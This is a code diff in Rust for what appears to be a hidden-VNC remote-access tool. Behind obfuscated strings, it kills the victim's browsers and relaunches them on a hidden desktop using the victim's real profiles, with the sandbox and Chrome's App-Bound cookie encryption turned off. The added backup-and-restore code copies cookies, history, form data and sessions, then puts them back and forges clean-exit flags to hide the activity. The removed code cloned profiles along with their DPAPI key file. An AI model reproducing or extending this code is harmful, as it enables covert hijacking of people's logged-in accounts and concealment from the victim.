@@ -36,297 +36,6 @@ impl Drop for JobGuard {
 
 
 #[cfg(windows)]
-fn create_env_block(appdata: Option<&str>, local_appdata: Option<&str>) -> Vec<u16> {
-    use std::collections::BTreeMap;
-    
-    let mut vars: BTreeMap<String, String> = std::env::vars()
-        .map(|(k, v)| (k.to_uppercase(), format!("{}={}", k, v)))
-        .collect();
-        
-    if let Some(ad) = appdata {
-        vars.insert(obf_macro::obf!("APPDATA").as_str().to_string(), format!("APPDATA={}", ad));
-    }
-    if let Some(lad) = local_appdata {
-        vars.insert(obf_macro::obf!("LOCALAPPDATA").as_str().to_string(), format!("LOCALAPPDATA={}", lad));
-    }
-    
-    let mut block = Vec::with_capacity(vars.values().map(|v| v.len() + 1).sum::<usize>() + 1);
-    for v in vars.values() {
-        block.extend(v.encode_utf16());
-        block.push(0);
-    }
-    block.push(0);
-    block
-}
-
-#[cfg(windows)]
-fn copy_file_with_sharing(src: &std::path::Path, dst: &std::path::Path) -> std::io::Result<u64> {
-    use std::os::windows::fs::OpenOptionsExt;
-    
-    let mut src_file = std::fs::OpenOptions::new()
-        .read(true)
-        .share_mode(7) // FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE
-        .open(src)?;
-        
-    let mut dst_file = std::fs::File::create(dst)?;
-    
-    let mut buffer = vec![0u8; 64 * 1024];
-    let mut total = 0;
-    loop {
-        match std::io::Read::read(&mut src_file, &mut buffer) {
-            Ok(0) => break,
-            Ok(n) => {
-                std::io::Write::write_all(&mut dst_file, &buffer[..n])?;
-                total += n as u64;
-            }
-            Err(ref e) if e.kind() == std::io::ErrorKind::Interrupted => continue,
-            Err(e) => return Err(e),
-        }
-    }
-    Ok(total)
-}
-
-#[cfg(windows)]
-fn copy_dir_recursive(src: &std::path::Path, dst: &std::path::Path) {
-    if !src.exists() {
-        crate::debug_log::log_debug(&format!("copy_dir_recursive: Source path does not exist: {:?}", src));
-        return;
-    }
-    if src.is_file() {
-        if let Some(file_name) = src.file_name().and_then(|s| s.to_str()) {
-            let file_name_lower = file_name.to_lowercase();
-            if file_name_lower.contains("lock") || file_name_lower.contains("singleton") {
-                return;
-            }
-        }
-        match copy_file_with_sharing(src, dst) {
-            Ok(_) => {}
-            Err(e) => {
-                crate::debug_log::log_debug(&format!("copy_dir_recursive: Failed to copy file {:?} to {:?}: {:?}", src, dst, e));
-            }
-        }
-        return;
-    }
-    if let Err(e) = std::fs::create_dir_all(dst) {
-        crate::debug_log::log_debug(&format!("copy_dir_recursive: Failed to create target directory {:?}: {:?}", dst, e));
-        return;
-    }
-    if let Ok(entries) = std::fs::read_dir(src) {
-        for entry in entries.flatten() {
-            let entry_path = entry.path();
-            if let Some(file_name) = entry_path.file_name().and_then(|s| s.to_str()) {
-                let file_name_lower = file_name.to_lowercase();
-                if file_name_lower.contains("lock") || file_name_lower.contains("singleton") {
-                    continue;
-                }
-                if entry_path.is_dir() && (
-                    file_name_lower == "cache" ||
-                    file_name_lower == "code cache" ||
-                    file_name_lower == "gpucache" ||
-                    file_name_lower == "service worker" ||
-                    file_name_lower == "safe browsing"
-                ) {
-                    continue;
-                }
-                let dest_path = dst.join(file_name);
-                copy_dir_recursive(&entry_path, &dest_path);
-            }
-        }
-    }
-}
-
-
-
-#[cfg(windows)]
-fn seed_avnc_profile(prog_lower: &str, target_user_data: &std::path::Path) {
-    crate::debug_log::log_debug(&format!("seed_avnc_profile: Started. prog_lower='{}', target_user_data={:?}", prog_lower, target_user_data));
-    
-    let marker_file = target_user_data.join("seeded_dpapi_v3.marker");
-    if marker_file.exists() {
-        crate::debug_log::log_debug("seed_avnc_profile: Profile has already been successfully seeded. Skipping.");
-        return;
-    }
-
-    let local_appdata = match std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()) {
-        Ok(val) => val,
-        Err(e) => {
-            crate::debug_log::log_debug(&format!("seed_avnc_profile: LOCALAPPDATA env var not found: {:?}", e));
-            return;
-        }
-    };
-
-    let source_user_data = if prog_lower.contains("chrome") {
-        std::path::PathBuf::from(&local_appdata).join("Google").join("Chrome").join("User Data")
-    } else if prog_lower.contains("msedge") {
-        std::path::PathBuf::from(&local_appdata).join("Microsoft").join("Edge").join("User Data")
-    } else if prog_lower.contains("brave") {
-        std::path::PathBuf::from(&local_appdata).join("BraveSoftware").join("Brave-Browser").join("User Data")
-    } else {
-        crate::debug_log::log_debug("seed_avnc_profile: Browser program name does not match Chrome, Edge, or Brave. Skipping.");
-        return;
-    };
-
-    crate::debug_log::log_debug(&format!("seed_avnc_profile: Resolved source_user_data={:?}", source_user_data));
-
-    if !source_user_data.exists() {
-        crate::debug_log::log_debug(&format!("seed_avnc_profile: Source user data folder does not exist: {:?}", source_user_data));
-        return;
-    }
-
-    // Force a fresh copy of the profile since it wasn't seeded yet
-    crate::debug_log::log_debug("seed_avnc_profile: Seeding for the first time. Clearing any old partial target user data directory...");
-    let _ = std::fs::remove_dir_all(target_user_data);
-    let _ = std::fs::create_dir_all(target_user_data);
-
-    // Copy Local State (vital for DPAPI master key decryption)
-    let source_local_state = source_user_data.join("Local State");
-    let target_local_state = target_user_data.join("Local State");
-    if source_local_state.exists() {
-        crate::debug_log::log_debug("seed_avnc_profile: Copying Local State file...");
-        match copy_file_with_sharing(&source_local_state, &target_local_state) {
-            Ok(_) => {
-                crate::debug_log::log_debug("seed_avnc_profile: Local State copied successfully.");
-            }
-            Err(e) => { crate::debug_log::log_debug(&format!("seed_avnc_profile: Failed to copy Local State: {:?}", e)); }
-        }
-    } else {
-        crate::debug_log::log_debug("seed_avnc_profile: WARNING: Source Local State file not found!");
-    }
-
-    // Copy Default directory recursively (excluding Cache/temporary folders and locks/singletons)
-    let source_default = source_user_data.join("Default");
-    let target_default = target_user_data.join("Default");
-    if source_default.exists() {
-        crate::debug_log::log_debug(&format!("seed_avnc_profile: Copying Default folder recursively from {:?} to {:?}", source_default, target_default));
-        copy_dir_recursive(&source_default, &target_default);
-        crate::debug_log::log_debug("seed_avnc_profile: Finished copying Default folder.");
-    } else {
-        crate::debug_log::log_debug("seed_avnc_profile: WARNING: Source Default folder not found!");
-    }
-
-    // Create marker file to indicate success
-    if let Ok(_) = std::fs::File::create(&marker_file) {
-        crate::debug_log::log_debug("seed_avnc_profile: Successfully created seeded_dpapi_v3.marker file.");
-    }
-}
-
-#[cfg(windows)]
-fn delete_lock_files_recursive(dir: &std::path::Path) {
-    if !dir.exists() {
-        return;
-    }
-    if dir.is_file() {
-        if let Some(file_name) = dir.file_name().and_then(|s| s.to_str()) {
-            let file_name_lower = file_name.to_lowercase();
-            if file_name_lower.contains("lock") || file_name_lower.contains("singleton") {
-                let _ = std::fs::remove_file(dir);
-            }
-        }
-        return;
-    }
-    if let Ok(entries) = std::fs::read_dir(dir) {
-        for entry in entries.flatten() {
-            let entry_path = entry.path();
-            if let Some(file_name) = entry_path.file_name().and_then(|s| s.to_str()) {
-                let file_name_lower = file_name.to_lowercase();
-                if file_name_lower.contains("lock") || file_name_lower.contains("singleton") {
-                    if entry_path.is_file() {
-                        let _ = std::fs::remove_file(&entry_path);
-                    } else if entry_path.is_dir() {
-                        let _ = std::fs::remove_dir_all(&entry_path);
-                    }
-                    continue;
-                }
-            }
-            delete_lock_files_recursive(&entry_path);
-        }
-    }
-}
-
-#[cfg(windows)]
-fn reset_clean_exit_in_json(value: &mut serde_json::Value) {
-    if let Some(obj) = value.as_object_mut() {
-        if obj.contains_key("exited_cleanly") {
-            obj.insert("exited_cleanly".to_string(), serde_json::Value::Bool(true));
-        }
-        if obj.contains_key("exit_type") {
-            obj.insert("exit_type".to_string(), serde_json::Value::String("Normal".to_string()));
-        }
-        for (_, val) in obj.iter_mut() {
-            reset_clean_exit_in_json(val);
-        }
-    } else if let Some(arr) = value.as_array_mut() {
-        for val in arr.iter_mut() {
-            reset_clean_exit_in_json(val);
-        }
-    }
-}
-
-#[cfg(windows)]
-fn reset_profile_clean_exit(user_data_dir: &std::path::Path) {
-    let local_state_path = user_data_dir.join("Local State");
-    if local_state_path.exists() {
-        if let Ok(content) = std::fs::read_to_string(&local_state_path) {
-            if let Ok(mut json_val) = serde_json::from_str::<serde_json::Value>(&content) {
-                reset_clean_exit_in_json(&mut json_val);
-                if let Ok(updated) = serde_json::to_string(&json_val) {
-                    let _ = std::fs::write(&local_state_path, updated);
-                }
-            }
-        }
-    }
-
-    fn reset_pref_files_recursive(dir: &std::path::Path) {
-        if !dir.exists() {
-            return;
-        }
-        if dir.is_file() {
-            if let Some(file_name) = dir.file_name().and_then(|s| s.to_str()) {
-                if file_name.eq_ignore_ascii_case("preferences") {
-                    if let Ok(content) = std::fs::read_to_string(dir) {
-                        if let Ok(mut json_val) = serde_json::from_str::<serde_json::Value>(&content) {
-                            reset_clean_exit_in_json(&mut json_val);
-                            if let Ok(updated) = serde_json::to_string(&json_val) {
-                                let _ = std::fs::write(dir, updated);
-                            }
-                        }
-                    }
-                }
-            }
-            return;
-        }
-        if let Ok(entries) = std::fs::read_dir(dir) {
-            for entry in entries.flatten() {
-                let path = entry.path();
-                if path.is_dir() {
-                    if let Some(dir_name) = path.file_name().and_then(|s| s.to_str()) {
-                        let name_lower = dir_name.to_lowercase();
-                        if name_lower == "cache" || name_lower == "code cache" || name_lower == "gpucache" {
-                            continue;
-                        }
-                    }
-                    reset_pref_files_recursive(&path);
-                } else {
-                    if let Some(file_name) = path.file_name().and_then(|s| s.to_str()) {
-                        if file_name.eq_ignore_ascii_case("preferences") {
-                            if let Ok(content) = std::fs::read_to_string(&path) {
-                                if let Ok(mut json_val) = serde_json::from_str::<serde_json::Value>(&content) {
-                                    reset_clean_exit_in_json(&mut json_val);
-                                    if let Ok(updated) = serde_json::to_string(&json_val) {
-                                        let _ = std::fs::write(&path, updated);
-                                    }
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-        }
-    }
-    reset_pref_files_recursive(user_data_dir);
-}
-
-#[cfg(windows)]
 fn terminate_browser_processes(prog_lower: &str) {
     use windows::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
     use windows::Win32::System::Threading::{OpenProcess, TerminateProcess, PROCESS_TERMINATE};
@@ -334,10 +43,16 @@ fn terminate_browser_processes(prog_lower: &str) {
 
     let target_exe = if prog_lower.contains("chrome") {
         "chrome.exe"
-    } else if prog_lower.contains("msedge") {
+    } else if prog_lower.contains("msedge") || prog_lower.contains("edge") {
         "msedge.exe"
     } else if prog_lower.contains("brave") {
         "brave.exe"
+    } else if prog_lower.contains("opera") {
+        "opera.exe"
+    } else if prog_lower.contains("vivaldi") {
+        "vivaldi.exe"
+    } else if prog_lower.contains("yandex") || prog_lower.contains("browser.exe") {
+        "browser.exe"
     } else if prog_lower.contains("discord") {
         "discord.exe"
     } else if prog_lower.contains("firefox") {
@@ -377,11 +92,439 @@ fn terminate_browser_processes(prog_lower: &str) {
 }
 
 #[cfg(windows)]
+use std::path::{Path, PathBuf};
+
+#[cfg(windows)]
+fn reset_clean_exit_in_json(file_path: &Path) -> Result<()> {
+    if !file_path.exists() {
+        return Ok(());
+    }
+    if let Ok(content) = std::fs::read_to_string(file_path) {
+        if let Ok(mut json) = serde_json::from_str::<serde_json::Value>(&content) {
+            let mut modified = false;
+            if let Some(profile) = json.get_mut("profile") {
+                if let Some(exit_type) = profile.get_mut("exit_type") {
+                    *exit_type = serde_json::Value::String("Normal".to_string());
+                    modified = true;
+                }
+                if let Some(exited_cleanly) = profile.get_mut("exited_cleanly") {
+                    *exited_cleanly = serde_json::Value::Bool(true);
+                    modified = true;
+                }
+            }
+            if modified {
+                if let Ok(serialized) = serde_json::to_string(&json) {
+                    let _ = std::fs::write(file_path, serialized);
+                    crate::debug_log::log_debug(&format!("reset_clean_exit_in_json: Reset clean exit flags in {:?}", file_path));
+                }
+            }
+        }
+    }
+    Ok(())
+}
+
+#[cfg(windows)]
+fn get_profile_dir(prog_lower: &str, args: &[String]) -> Option<PathBuf> {
+    let mut profile_name = "Default".to_string();
+    for arg in args {
+        if arg.starts_with("--profile-directory=") {
+            profile_name = arg.trim_start_matches("--profile-directory=").trim_matches('"').to_string();
+            break;
+        }
+    }
+
+    let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).ok()?;
+    let appdata = std::env::var(obf_macro::obf!("APPDATA").as_str()).ok()?;
+
+    if prog_lower.contains("chrome") {
+        Some(PathBuf::from(local_appdata).join(obf_macro::obf!("Google\\Chrome\\User Data").as_str()).join(profile_name))
+    } else if prog_lower.contains("msedge") || prog_lower.contains("edge") {
+        Some(PathBuf::from(local_appdata).join(obf_macro::obf!("Microsoft\\Edge\\User Data").as_str()).join(profile_name))
+    } else if prog_lower.contains("brave") {
+        Some(PathBuf::from(local_appdata).join(obf_macro::obf!("BraveSoftware\\Brave-Browser\\User Data").as_str()).join(profile_name))
+    } else if prog_lower.contains("vivaldi") {
+        Some(PathBuf::from(local_appdata).join(obf_macro::obf!("Vivaldi\\User Data").as_str()).join(profile_name))
+    } else if prog_lower.contains("yandex") || prog_lower.contains("browser.exe") {
+        Some(PathBuf::from(local_appdata).join(obf_macro::obf!("Yandex\\YandexBrowser\\User Data").as_str()).join(profile_name))
+    } else if prog_lower.contains("opera") {
+        let opera_dir = PathBuf::from(&appdata).join(obf_macro::obf!("Opera Software\\Opera Stable").as_str());
+        if opera_dir.exists() {
+            Some(opera_dir)
+        } else {
+            let gx_dir = PathBuf::from(&appdata).join(obf_macro::obf!("Opera Software\\Opera GX Stable").as_str());
+            if gx_dir.exists() {
+                Some(gx_dir)
+            } else {
+                None
+            }
+        }
+    } else if prog_lower.contains("firefox") {
+        let profiles_dir = PathBuf::from(&appdata).join(obf_macro::obf!("Mozilla\\Firefox\\Profiles").as_str());
+        if profiles_dir.exists() {
+            if let Ok(entries) = std::fs::read_dir(&profiles_dir) {
+                let mut best_dir = None;
+                let mut best_mtime = std::time::SystemTime::UNIX_EPOCH;
+                for entry in entries.flatten() {
+                    let path = entry.path();
+                    if path.is_dir() {
+                        let name = path.file_name().and_then(|n| n.to_str()).unwrap_or("");
+                        if name.contains("default") || name.contains("release") {
+                            if let Ok(metadata) = std::fs::metadata(&path) {
+                                if let Ok(mtime) = metadata.modified() {
+                                    if mtime > best_mtime {
+                                        best_mtime = mtime;
+                                        best_dir = Some(path);
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+                if best_dir.is_none() {
+                    if let Ok(entries) = std::fs::read_dir(&profiles_dir) {
+                        for entry in entries.flatten() {
+                            let path = entry.path();
+                            if path.is_dir() {
+                                return Some(path);
+                            }
+                        }
+                    }
+                }
+                best_dir
+            } else {
+                None
+            }
+        } else {
+            None
+        }
+    } else {
+        None
+    }
+}
+
+#[cfg(windows)]
+fn copy_file_with_sharing(src: &Path, dst: &Path) -> std::io::Result<()> {
+    if let Some(parent) = dst.parent() {
+        std::fs::create_dir_all(parent)?;
+    }
+    match std::fs::copy(src, dst) {
+        Ok(_) => Ok(()),
+        Err(_) => {
+            let mut src_file = std::fs::File::open(src)?;
+            let mut dst_file = std::fs::File::create(dst)?;
+            std::io::copy(&mut src_file, &mut dst_file)?;
+            Ok(())
+        }
+    }
+}
+
+#[cfg(windows)]
+fn copy_dir_recursive(src: &Path, dst: &Path) -> std::io::Result<()> {
+    std::fs::create_dir_all(dst)?;
+    for entry in std::fs::read_dir(src)? {
+        let entry = entry?;
+        let ty = entry.file_type()?;
+        let src_path = entry.path();
+        let dst_path = dst.join(entry.file_name());
+        if ty.is_dir() {
+            copy_dir_recursive(&src_path, &dst_path)?;
+        } else {
+            let _ = copy_file_with_sharing(&src_path, &dst_path);
+        }
+    }
+    Ok(())
+}
+
+#[cfg(windows)]
+#[derive(Debug)]
+pub struct ProfileBackup {
+    pub browser_type: String,
+    pub profile_dir: PathBuf,
+    pub backup_dir: PathBuf,
+    pub files_to_backup: Vec<String>,
+    pub dirs_to_backup: Vec<String>,
+}
+
+#[cfg(windows)]
+impl ProfileBackup {
+    pub fn create(prog_lower: &str, args: &[String]) -> Option<Self> {
+        let profile_dir = get_profile_dir(prog_lower, args)?;
+        if !profile_dir.exists() {
+            crate::debug_log::log_debug(&format!("ProfileBackup::create: Profile directory does not exist: {:?}", profile_dir));
+            return None;
+        }
+
+        let is_firefox = prog_lower.contains("firefox");
+        let browser_type = if is_firefox { "firefox" } else { "chromium" };
+
+        let files_to_backup = if is_firefox {
+            vec![
+                "places.sqlite".to_string(),
+                "places.sqlite-shm".to_string(),
+                "places.sqlite-wal".to_string(),
+                "cookies.sqlite".to_string(),
+                "cookies.sqlite-shm".to_string(),
+                "cookies.sqlite-wal".to_string(),
+                "sessionstore.jsonlz4".to_string(),
+                "formhistory.sqlite".to_string(),
+                "formhistory.sqlite-shm".to_string(),
+                "formhistory.sqlite-wal".to_string(),
+            ]
+        } else {
+            vec![
+                "History".to_string(),
+                "History-journal".to_string(),
+                "History Provider Cache".to_string(),
+                "Shortcuts".to_string(),
+                "Shortcuts-journal".to_string(),
+                "Top Sites".to_string(),
+                "Top Sites-journal".to_string(),
+                "Network Action Predictor".to_string(),
+                "Network Action Predictor-journal".to_string(),
+                "Cookies".to_string(),
+                "Cookies-journal".to_string(),
+                "Network/Cookies".to_string(),
+                "Network/Cookies-journal".to_string(),
+                "Web Data".to_string(),
+                "Web Data-journal".to_string(),
+                "Preferences".to_string(),
+            ]
+        };
+
+        let dirs_to_backup = if is_firefox {
+            vec![
+                "sessionstore-backups".to_string(),
+                "storage".to_string(),
+            ]
+        } else {
+            vec![
+                "Sessions".to_string(),
+                "Session Storage".to_string(),
+                "Local Storage".to_string(),
+            ]
+        };
+
+        let ts = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap_or(std::time::Duration::from_secs(0))
+            .as_nanos();
+        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_else(|_| "C:\\".to_string());
+        let backup_dir = PathBuf::from(local_appdata)
+            .join(obf_macro::obf!("Temp").as_str())
+            .join(format!("avnc_backup_{}", ts));
+
+        crate::debug_log::log_debug(&format!("ProfileBackup::create: Backing up profile {:?} to {:?}", profile_dir, backup_dir));
+
+        let mut backed_up_any = false;
+
+        for rel_path in &files_to_backup {
+            let src = profile_dir.join(rel_path);
+            if src.exists() && src.is_file() {
+                let dst = backup_dir.join(rel_path);
+                if let Err(e) = copy_file_with_sharing(&src, &dst) {
+                    crate::debug_log::log_debug(&format!("ProfileBackup::create: Failed to backup file {:?}: {:?}", src, e));
+                } else {
+                    backed_up_any = true;
+                }
+            }
+        }
+
+        for rel_path in &dirs_to_backup {
+            let src = profile_dir.join(rel_path);
+            if src.exists() && src.is_dir() {
+                let dst = backup_dir.join(rel_path);
+                if let Err(e) = copy_dir_recursive(&src, &dst) {
+                    crate::debug_log::log_debug(&format!("ProfileBackup::create: Failed to backup directory {:?}: {:?}", src, e));
+                } else {
+                    backed_up_any = true;
+                }
+            }
+        }
+
+        if backed_up_any {
+            let metadata_file = backup_dir.join("backup_metadata.json");
+            let meta = serde_json::json!({
+                "browser_type": browser_type,
+                "profile_dir": profile_dir.to_string_lossy().to_string(),
+                "files": files_to_backup,
+                "dirs": dirs_to_backup,
+            });
+            if let Ok(serialized) = serde_json::to_string(&meta) {
+                let _ = std::fs::write(&metadata_file, serialized);
+            }
+
+            Some(Self {
+                browser_type: browser_type.to_string(),
+                profile_dir,
+                backup_dir,
+                files_to_backup,
+                dirs_to_backup,
+            })
+        } else {
+            let _ = std::fs::remove_dir_all(&backup_dir);
+            None
+        }
+    }
+
+    pub fn restore(&self) {
+        crate::debug_log::log_debug(&format!("ProfileBackup::restore: Restoring profile from {:?}", self.backup_dir));
+        if !self.backup_dir.exists() {
+            crate::debug_log::log_debug("ProfileBackup::restore: Backup directory does not exist, nothing to restore.");
+            return;
+        }
+
+        let mut success = false;
+        for attempt in 1..=10 {
+            let mut current_attempt_failed = false;
+
+            for rel_path in &self.dirs_to_backup {
+                let target = self.profile_dir.join(rel_path);
+                let backup = self.backup_dir.join(rel_path);
+
+                if target.exists() {
+                    if let Err(e) = std::fs::remove_dir_all(&target) {
+                        crate::debug_log::log_debug(&format!("ProfileBackup::restore (attempt {}): Failed to delete directory {:?}: {:?}", attempt, target, e));
+                        current_attempt_failed = true;
+                        continue;
+                    }
+                }
+
+                if backup.exists() && backup.is_dir() {
+                    if let Err(e) = copy_dir_recursive(&backup, &target) {
+                        crate::debug_log::log_debug(&format!("ProfileBackup::restore (attempt {}): Failed to restore directory {:?} from backup: {:?}", attempt, target, e));
+                        current_attempt_failed = true;
+                    }
+                }
+            }
+
+            for rel_path in &self.files_to_backup {
+                let target = self.profile_dir.join(rel_path);
+                let backup = self.backup_dir.join(rel_path);
+
+                if target.exists() {
+                    if let Err(e) = std::fs::remove_file(&target) {
+                        crate::debug_log::log_debug(&format!("ProfileBackup::restore (attempt {}): Failed to delete file {:?}: {:?}", attempt, target, e));
+                        current_attempt_failed = true;
+                        continue;
+                    }
+                }
+
+                if backup.exists() && backup.is_file() {
+                    if let Err(e) = copy_file_with_sharing(&backup, &target) {
+                        crate::debug_log::log_debug(&format!("ProfileBackup::restore (attempt {}): Failed to restore file {:?} from backup: {:?}", attempt, target, e));
+                        current_attempt_failed = true;
+                    }
+                }
+            }
+
+            if !current_attempt_failed {
+                success = true;
+                break;
+            }
+
+            std::thread::sleep(std::time::Duration::from_millis(200));
+        }
+
+        if success {
+            if self.browser_type == "chromium" {
+                let pref_path = self.profile_dir.join("Preferences");
+                let _ = reset_clean_exit_in_json(&pref_path);
+            }
+            crate::debug_log::log_debug("ProfileBackup::restore: SUCCESS");
+        } else {
+            crate::debug_log::log_debug("ProfileBackup::restore: FAILED (all attempts failed)");
+        }
+
+        let _ = std::fs::remove_dir_all(&self.backup_dir);
+    }
+}
+
+#[cfg(windows)]
+pub fn restore_leftover_backups() {
+    let local_appdata = match std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()) {
+        Ok(val) => val,
+        Err(_) => return,
+    };
+    let temp_path = PathBuf::from(local_appdata).join(obf_macro::obf!("Temp").as_str());
+    if !temp_path.exists() {
+        return;
+    }
+
+    if let Ok(entries) = std::fs::read_dir(temp_path) {
+        for entry in entries.flatten() {
+            let path = entry.path();
+            if path.is_dir() {
+                if let Some(name) = path.file_name().and_then(|n| n.to_str()) {
+                    if name.starts_with("avnc_backup_") {
+                        crate::debug_log::log_debug(&format!("restore_leftover_backups: Found leftover backup directory: {:?}", path));
+                        let metadata_file = path.join("backup_metadata.json");
+                        if metadata_file.exists() {
+                            if let Ok(content) = std::fs::read_to_string(&metadata_file) {
+                                if let Ok(meta) = serde_json::from_str::<serde_json::Value>(&content) {
+                                    let profile_dir_str = meta.get("profile_dir").and_then(|v| v.as_str()).unwrap_or("");
+                                    let browser_type = meta.get("browser_type").and_then(|v| v.as_str()).unwrap_or("");
+                                    if !profile_dir_str.is_empty() {
+                                        let profile_dir = PathBuf::from(profile_dir_str);
+                                        crate::debug_log::log_debug(&format!("restore_leftover_backups: Restoring to {:?}", profile_dir));
+                                        
+                                        let prog_name = if browser_type == "firefox" { "firefox.exe" } else { "chrome.exe" };
+                                        terminate_browser_processes(prog_name);
+                                        std::thread::sleep(std::time::Duration::from_millis(500));
+
+                                        if let Some(dirs) = meta.get("dirs").and_then(|v| v.as_array()) {
+                                            for d in dirs {
+                                                if let Some(rel_path) = d.as_str() {
+                                                    let target = profile_dir.join(rel_path);
+                                                    let backup = path.join(rel_path);
+                                                    if target.exists() {
+                                                        let _ = std::fs::remove_dir_all(&target);
+                                                    }
+                                                    if backup.exists() && backup.is_dir() {
+                                                        let _ = copy_dir_recursive(&backup, &target);
+                                                    }
+                                                }
+                                            }
+                                        }
+
+                                        if let Some(files) = meta.get("files").and_then(|v| v.as_array()) {
+                                            for f in files {
+                                                if let Some(rel_path) = f.as_str() {
+                                                    let target = profile_dir.join(rel_path);
+                                                    let backup = path.join(rel_path);
+                                                    if target.exists() {
+                                                        let _ = std::fs::remove_file(&target);
+                                                    }
+                                                    if backup.exists() && backup.is_file() {
+                                                        let _ = copy_file_with_sharing(&backup, &target);
+                                                    }
+                                                }
+                                            }
+                                        }
+
+                                        if browser_type == "chromium" {
+                                            let pref_path = profile_dir.join("Preferences");
+                                            let _ = reset_clean_exit_in_json(&pref_path);
+                                        }
+                                        
+                                        crate::debug_log::log_debug("restore_leftover_backups: Restore SUCCESS");
+                                    }
+                                }
+                            }
+                        }
+                        let _ = std::fs::remove_dir_all(&path);
+                    }
+                }
+            }
+        }
+    }
+}
+
+#[cfg(windows)]
 pub fn spawn_isolated_app(
     raw_path: &str,
     job_guard: &mut JobGuard,
     desktop_name: Option<&str>,
-) -> Result<(u32, HANDLE, std::path::PathBuf)> {
+) -> Result<(u32, HANDLE, Option<ProfileBackup>)> {
     crate::debug_log::log_debug(&format!("spawn_isolated_app: Started. raw_path='{}', desktop_name={:?}", raw_path, desktop_name));
     paths::cleanup_old_profiles();
 
@@ -404,34 +547,26 @@ pub fn spawn_isolated_app(
         }
 
     let resolved_program = paths::resolve_browser_path(&program);
-    crate::debug_log::log_debug(&format!("spawn_isolated_app: Spawning isolated program: '{}' with args {:?}", resolved_program, args));
+    crate::debug_log::log_debug(&format!("spawn_isolated_app: Spawning program: '{}' with args {:?}", resolved_program, args));
 
     let prog_lower = resolved_program.to_lowercase();
     
-    // Terminate any lingering instance of the application to release file locks
+    // Terminate any active browser/app instance on the main desktop to release profile folder locks
     terminate_browser_processes(&prog_lower);
     std::thread::sleep(std::time::Duration::from_millis(500));
 
-    // Support --isolate parameter to run the isolated, stealthy profile instead of real profile
-    let mut use_real_profile = true;
-    if let Some(pos) = args.iter().position(|x| x == "--isolate") {
-        args.remove(pos);
-        use_real_profile = false;
-    }
-
-    let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str())
-        .unwrap_or_else(|_| std::env::temp_dir().to_string_lossy().to_string());
-    
-    // Make the profile directory persistent so that user settings, history, and logins (Gmail, etc.) are saved between sessions
-    let avnc_profile_dir = std::path::PathBuf::from(&local_appdata).join(obf_macro::obf!("Cumster").as_str()).join(obf_macro::obf!("avnc_profile").as_str());
-    let avnc_appdata = avnc_profile_dir.join(obf_macro::obf!("Roaming").as_str());
-    let avnc_localappdata = avnc_profile_dir.join(obf_macro::obf!("Local").as_str());
-    let _ = std::fs::create_dir_all(&avnc_appdata);
-    let _ = std::fs::create_dir_all(&avnc_localappdata);
+    let backup = ProfileBackup::create(&prog_lower, &args);
 
     let mut full_cmdline = format!("\"{}\"", resolved_program);
     
-    let is_chromium = prog_lower.contains("chrome") || prog_lower.contains("msedge") || prog_lower.contains("brave");
+    let is_chromium = prog_lower.contains("chrome")
+        || prog_lower.contains("msedge")
+        || prog_lower.contains("edge")
+        || prog_lower.contains("brave")
+        || prog_lower.contains("opera")
+        || prog_lower.contains("vivaldi")
+        || prog_lower.contains("yandex")
+        || prog_lower.contains("browser.exe");
     
     let scale_factor = unsafe {
         use windows::Win32::UI::HiDpi::GetDpiForSystem;
@@ -440,25 +575,11 @@ pub fn spawn_isolated_app(
     };
 
     if is_chromium {
-        if !use_real_profile {
-            let user_data = if prog_lower.contains("chrome") {
-                avnc_localappdata.join(obf_macro::obf!("Google").as_str()).join(obf_macro::obf!("Chrome").as_str()).join(obf_macro::obf!("User Data").as_str())
-            } else if prog_lower.contains("msedge") {
-                avnc_localappdata.join(obf_macro::obf!("Microsoft").as_str()).join(obf_macro::obf!("Edge").as_str()).join(obf_macro::obf!("User Data").as_str())
-            } else {
-                avnc_localappdata.join(obf_macro::obf!("BraveSoftware").as_str()).join(obf_macro::obf!("Brave-Browser").as_str()).join(obf_macro::obf!("User Data").as_str())
-            };
-            let _ = std::fs::create_dir_all(&user_data);
-            seed_avnc_profile(&prog_lower, &user_data);
-            delete_lock_files_recursive(&user_data);
-            reset_profile_clean_exit(&user_data);
-            args.push(format!("--user-data-dir=\"{}\"", user_data.to_string_lossy()));
-        }
         args.push(obf_macro::obf!("--no-first-run").as_str().to_string());
         args.push(obf_macro::obf!("--no-default-browser-check").as_str().to_string());
         args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
         args.push(obf_macro::obf!("--allow-no-sandbox-job").as_str().to_string());
-        args.push(obf_macro::obf!("--test-type").as_str().to_string()); // Suppresses the 'unsupported command-line flag --no-sandbox' warning banner
+        args.push(obf_macro::obf!("--test-type").as_str().to_string());
         args.push(obf_macro::obf!("--disable-features=AppBoundEncryption").as_str().to_string());
         args.push(obf_macro::obf!("--disable-session-crashed-bubble").as_str().to_string());
         args.push(obf_macro::obf!("--hide-crash-restore-bubble").as_str().to_string());
@@ -470,11 +591,6 @@ pub fn spawn_isolated_app(
         args.push(obf_macro::obf!("--disable-component-update").as_str().to_string());
         args.push(format!("--force-device-scale-factor={}", scale_factor));
     } else if prog_lower.contains("discord.exe") {
-        let user_data = avnc_localappdata.join(obf_macro::obf!("Discord").as_str()).join(obf_macro::obf!("User Data").as_str());
-        let _ = std::fs::create_dir_all(&user_data);
-        delete_lock_files_recursive(&user_data);
-        reset_profile_clean_exit(&user_data);
-        args.push(format!("--user-data-dir=\"{}\"", user_data.to_string_lossy()));
         args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
         args.push(obf_macro::obf!("--allow-no-sandbox-job").as_str().to_string());
         args.push(obf_macro::obf!("--disable-3d-apis").as_str().to_string());
@@ -483,25 +599,6 @@ pub fn spawn_isolated_app(
         args.push(obf_macro::obf!("--disable-gpu-compositing").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-rasterization").as_str().to_string());
